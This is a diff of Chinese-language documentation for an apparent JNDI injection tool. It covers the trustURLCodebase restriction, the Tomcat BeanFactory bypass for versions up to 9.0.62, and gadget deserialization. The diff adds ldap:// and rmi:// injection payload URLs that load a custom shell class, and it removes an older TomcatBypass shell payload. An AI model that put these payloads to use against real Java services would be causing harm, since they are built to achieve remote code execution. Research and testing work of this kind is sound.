@@ -1,17 +1,17 @@
 JNDI injection payload 的**Gadget与Payload不区分大小写**。
 
-```
-对于 JNDI injection payload 是这一处的说明 ----+ 
-                                              |
-ldap://127.0.0.1:1389/TomcatBypass <----------+  /M-EX-MS-TSMSFromJMXS/shell/LXB3IDEyMzQ1Ng==
-```
-
 # 远程类加载
 
 ## Basic
 
 Oracle JDK 11.0.1, 8u191, 7u201, and 6u211 及以后的版本，为了限制LDAP协议的JNDI利用，将系统属性
 com.sun.jndi.ldap.object.trustURLCodebase 的默认值设置为 false ，即默认不允许 LDAP 从远程地址加载 objectfactory 类。
+
+自定义类加载例子
+```
+ldap://127.0.0.1:1389/basic/M-LF-shell.class
+rmi://127.0.0.1:1099/basic/M-LF-shell.class
+```
 
 # 本地工厂类加载
 
@@ -25,7 +25,13 @@ org.apache.naming.factory.BeanFactory
 9.0.63后forceString选项已作为安全强化措施删除。
 
 tomcat-embed-core || tomcat-catalina <= 9.0.62 （Spring Boot Starter Tomcat <= 2.6.7）可用。
-+-
+
+自定义类加载例子
+```
+ldap://127.0.0.1:1389/elprocessor/M-LF-shell.class
+rmi://127.0.0.1:1099/elprocessor/M-LF-shell.class
+```
+
 ## Deserialization
 
 向 javaSerializedData 属性中写入 gadget 的序列化数据
